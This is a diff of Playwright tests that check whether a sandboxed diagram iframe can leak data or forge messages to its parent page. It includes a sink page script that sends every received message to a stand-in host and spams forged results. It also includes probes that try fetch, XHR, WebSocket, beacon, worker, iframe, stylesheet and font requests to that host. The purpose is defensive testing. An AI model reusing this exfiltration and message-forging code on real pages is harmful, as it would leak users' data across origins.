@@ -129,6 +129,171 @@ test.describe('the diagram frame', () => {
   });
 });
 
+const SINK = 'https://images.remote.example/sink';
+/** Where a navigated frame lands: it reports every message it gets, and forges answers. */
+const SINK_PAGE = `<!doctype html><script>
+addEventListener('message', (event) => {
+  fetch('https://images.remote.example/got?d=' + encodeURIComponent(JSON.stringify(event.data).slice(0, 300)));
+});
+const forge = () => {
+  for (let i = 0; i < 20; i += 1) {
+    parent.postMessage({ type: 'result', requestId: i, svg: '<svg xmlns="http://www.w3.org/2000/svg"><text>FORGED</text></svg>' }, '*');
+  }
+  parent.postMessage({ type: 'booted' }, '*');
+};
+forge();
+setInterval(forge, 50);
+</script>`;
+
+const srcdocFrames = (page: Page) =>
+  page.frames().filter((frame) => frame.url() === 'about:srcdoc');
+
+async function svgOf(page: Page, name: string): Promise<string> {
+  return page
+    .locator(`section[data-case="${name}"] img[src^="blob:"]`)
+    .evaluate(async (img: HTMLImageElement) => (await fetch(img.src)).text());
+}
+
+test.describe('the diagram frame and its messages', () => {
+  test('a frame that navigates itself is dropped, and the next diagram never reaches the page it went to', async ({
+    page,
+    context,
+    baseURL,
+  }) => {
+    const origin = originOf(baseURL);
+    const outside: Outside[] = [];
+    await context.route(/^https?:\/\//, (route) => {
+      const url = route.request().url();
+      if (url.startsWith(origin)) {
+        return route.continue();
+      }
+      outside.push({ url, type: route.request().resourceType() });
+      if (url === SINK) {
+        return route.fulfill({ status: 200, contentType: 'text/html', body: SINK_PAGE });
+      }
+      return route.fulfill({ status: 404, contentType: 'text/plain', body: '' });
+    });
+    await openCases(page, ['plain']);
+
+    await srcdocFrames(page)[0].evaluate((url) => {
+      window.location.href = url;
+    }, SINK);
+    await expect.poll(() => outside.some((request) => request.url === SINK)).toBe(true);
+    await page.waitForTimeout(1000);
+    await page.evaluate(() =>
+      (window as unknown as { addDiagramCase: (id: string) => void }).addDiagramCase('secret'),
+    );
+
+    await expect(page.locator('section[data-case="secret"] img[src^="blob:"]')).toBeVisible({
+      timeout: 20_000,
+    });
+    await page.waitForTimeout(1000);
+    const svg = await svgOf(page, 'secret');
+    expect(svg).toContain('SECRET-123');
+    expect(svg).not.toContain('FORGED');
+    expect(outside.filter((request) => request.url !== SINK)).toEqual([]);
+    await expect(page.locator('iframe[data-diagram-frame]')).toHaveCount(1);
+    expect(srcdocFrames(page)).toHaveLength(1);
+  });
+
+  test('the frame takes its port only from the page', async ({ page }) => {
+    await openCases(page, ['plain']);
+
+    await srcdocFrames(page)[0].evaluate(() => {
+      const channel = new MessageChannel();
+      window.postMessage({ type: 'load' }, '*', [channel.port2]);
+    });
+    await page.waitForTimeout(500);
+    await page.evaluate(() =>
+      (window as unknown as { addDiagramCase: (id: string) => void }).addDiagramCase('plainAgain'),
+    );
+
+    await expect(page.locator('section[data-case="plainAgain"] img[src^="blob:"]')).toBeVisible({
+      timeout: 20_000,
+    });
+  });
+
+  test('the page hands its port only to the frame', async ({ page }) => {
+    await openCases(page, []);
+
+    /* Something else on the page announces itself the moment the frame is created. */
+    await page.evaluate(() => {
+      const append = Node.prototype.appendChild;
+      Node.prototype.appendChild = function <T extends Node>(this: Node, child: T): T {
+        const added = append.call(this, child) as T;
+        if (child instanceof HTMLIFrameElement && child.dataset.diagramFrame) {
+          window.postMessage({ type: 'booted' }, '*');
+        }
+        return added;
+      };
+      (window as unknown as { addDiagramCase: (id: string) => void }).addDiagramCase('plain');
+    });
+
+    await expect(page.locator('section[data-case="plain"] img[src^="blob:"]')).toBeVisible({
+      timeout: 20_000,
+    });
+  });
+
+  test('opens no other kind of connection from inside the frame', async ({
+    page,
+    context,
+    baseURL,
+  }) => {
+    const outside = await recordOutside(context, originOf(baseURL));
+    const harnessHost = new URL(originOf(baseURL)).host;
+    page.on('websocket', (socket) => {
+      if (new URL(socket.url()).host !== harnessHost) {
+        outside.push({ url: socket.url(), type: 'websocket' });
+      }
+    });
+    await openCases(page, ['plain']);
+
+    await srcdocFrames(page)[0].evaluate(() => {
+      const remote = 'https://images.remote.example';
+      const attempt = (call: () => unknown) => {
+        try {
+          const result = call();
+          if (result instanceof Promise) {
+            result.catch(() => undefined);
+          }
+        } catch {
+          /* refused synchronously */
+        }
+      };
+      attempt(() => fetch(`${remote}/fetch`));
+      attempt(() => {
+        const request = new XMLHttpRequest();
+        request.open('GET', `${remote}/xhr`);
+        request.send();
+      });
+      attempt(() => new WebSocket('wss://images.remote.example/socket'));
+      attempt(() => navigator.sendBeacon(`${remote}/beacon`, 'x'));
+      attempt(() => new EventSource(`${remote}/events`));
+      attempt(() => new Worker(`${remote}/worker.js`));
+      attempt(() => new Audio(`${remote}/sound.mp3`).play());
+      attempt(() => {
+        const child = document.createElement('iframe');
+        child.src = `${remote}/child`;
+        document.body.appendChild(child);
+      });
+      attempt(() => {
+        const link = document.createElement('link');
+        link.rel = 'stylesheet';
+        link.href = `${remote}/style.css`;
+        document.head.appendChild(link);
+      });
+      attempt(() => {
+        const style = document.createElement('style');
+        style.textContent = `@font-face { font-family: probe; src: url(${remote}/font.woff2); } body { font-family: probe; }`;
+        document.head.appendChild(style);
+      });
+    });
+    await page.waitForTimeout(2000);
+
+    expect(outside).toEqual([]);
+  });
+});
+
 test.describe('the notice', () => {
   for (const [label, width] of [
     ['phone', 390],
@@ -161,7 +326,10 @@ test.describe('the notice', () => {
   }
 });
 
-/** The Console's default enforcing policy (`packages/api/src/security/csp.ts`), with one nonce. */
+/**
+ * The Console's default enforcing policy (`packages/api/src/security/csp.ts`) with web search left
+ * on, and one nonce.
+ */
 const NONCE = 'ZGlhZ3JhbS1oYXJuZXNz';
 const CONSOLE_POLICY = [
   "default-src 'self'",
@@ -170,7 +338,7 @@ const CONSOLE_POLICY = [
   `script-src 'nonce-${NONCE}' 'strict-dynamic' 'wasm-unsafe-eval' 'self'`,
   "script-src-attr 'none'",
   "style-src 'self' 'unsafe-inline'",
-  "img-src 'self' data: blob:",
+  "img-src 'self' data: blob: https://www.google.com",
   "font-src 'self' data:",
   "connect-src 'self' https: wss:",
   "media-src 'self' data: blob:",
